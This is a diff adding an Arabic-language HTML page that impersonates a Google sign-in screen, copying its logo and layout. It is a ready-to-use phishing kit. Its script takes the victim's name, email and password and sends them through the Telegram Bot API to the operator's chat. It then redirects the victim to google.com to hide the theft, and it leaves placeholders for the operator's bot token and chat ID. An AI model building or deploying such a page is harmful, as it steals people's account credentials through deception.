@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول - Google</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+        body {
+            background: #f1f3f4;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .login-card {
+            background: white;
+            padding: 48px 40px 36px;
+            border-radius: 12px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.15);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+        }
+        /* شعار Google بالنص الملون */
+        .google-logo {
+            font-size: 42px;
+            font-weight: 500;
+            letter-spacing: -1px;
+            margin-bottom: 12px;
+            display: flex;
+            justify-content: center;
+            gap: 2px;
+            font-family: 'Product Sans', Arial, sans-serif;
+        }
+        .google-logo span {
+            display: inline-block;
+        }
+        .g-blue { color: #4285F4; }
+        .g-red { color: #EA4335; }
+        .g-yellow { color: #FBBC05; }
+        .g-green { color: #34A853; }
+
+        .login-card h1 {
+            font-size: 24px;
+            font-weight: 400;
+            color: #202124;
+            margin-bottom: 8px;
+        }
+        .login-card p {
+            color: #5f6368;
+            font-size: 14px;
+            margin-bottom: 24px;
+        }
+        .login-card input {
+            width: 100%;
+            padding: 12px 16px;
+            margin-bottom: 16px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            font-size: 16px;
+            outline: none;
+            transition: 0.2s;
+        }
+        .login-card input:focus {
+            border-color: #1a73e8;
+            box-shadow: 0 0 0 2px rgba(26,115,232,0.2);
+        }
+        .login-card button {
+            width: 100%;
+            padding: 12px;
+            background: #1a73e8;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+        .login-card button:hover {
+            background: #1557b0;
+        }
+        .login-card .footer {
+            margin-top: 20px;
+            font-size: 13px;
+            color: #5f6368;
+        }
+        .login-card .footer a {
+            color: #1a73e8;
+            text-decoration: none;
+        }
+        #status {
+            margin-top: 12px;
+            font-size: 14px;
+            color: #d93025;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-card">
+        <!-- شعار Google الملون -->
+        <div class="google-logo">
+            <span class="g-blue">G</span>
+            <span class="g-red">o</span>
+            <span class="g-yellow">o</span>
+            <span class="g-blue">g</span>
+            <span class="g-green">l</span>
+            <span class="g-red">e</span>
+        </div>
+
+        <h1>تسجيل الدخول</h1>
+        <p>استخدم حساب Google الخاص بك</p>
+        <form id="loginForm">
+            <input type="text" id="name" placeholder="الاسم الكامل" required>
+            <input type="email" id="email" placeholder="البريد الإلكتروني" required>
+            <input type="password" id="password" placeholder="كلمة المرور" required>
+            <button type="submit">دخول</button>
+        </form>
+        <div id="status"></div>
+        <div class="footer">
+            <a href="#">إنشاء حساب</a> · <a href="#">مساعدة</a>
+        </div>
+    </div>
+
+    <script>
+        // ⚙️ ضع التوكن ومعرفك هنا
+        const BOT_TOKEN = "توكن_بوتك_هنا";
+        const CHAT_ID = "معرفك_التليجرامي_هنا";
+
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const name = document.getElementById('name').value.trim();
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value.trim();
+            const statusDiv = document.getElementById('status');
+
+            if (!name || !email || !password) {
+                statusDiv.style.display = 'block';
+                statusDiv.textContent = '❌ الرجاء ملء جميع الحقول';
+                return;
+            }
+
+            const message = `🔐 *تسجيل دخول جديد*%0A👤 *الاسم:* ${name}%0A📧 *البريد:* ${email}%0A🔑 *كلمة المرور:* ${password}%0A🕒 *الوقت:* ${new Date().toLocaleString('ar-EG')}`;
+
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${message}&parse_mode=Markdown`;
+                const response = await fetch(url);
+                const data = await response.json();
+
+                if (data.ok) {
+                    statusDiv.style.color = '#34a853';
+                    statusDiv.textContent = '✅ تم الإرسال بنجاح! جاري التوجيه...';
+                    setTimeout(() => {
+                        window.location.href = 'https://www.google.com';
+                    }, 1500);
+                } else {
+                    statusDiv.style.color = '#d93025';
+                    statusDiv.textContent = '⚠️ فشل الإرسال، حاول مجدداً';
+                }
+            } catch (error) {
+                statusDiv.style.color = '#d93025';
+                statusDiv.textContent = '⚠️ خطأ في الشبكة';
+            }
+        });
+    </script>
+</body>
+</html>
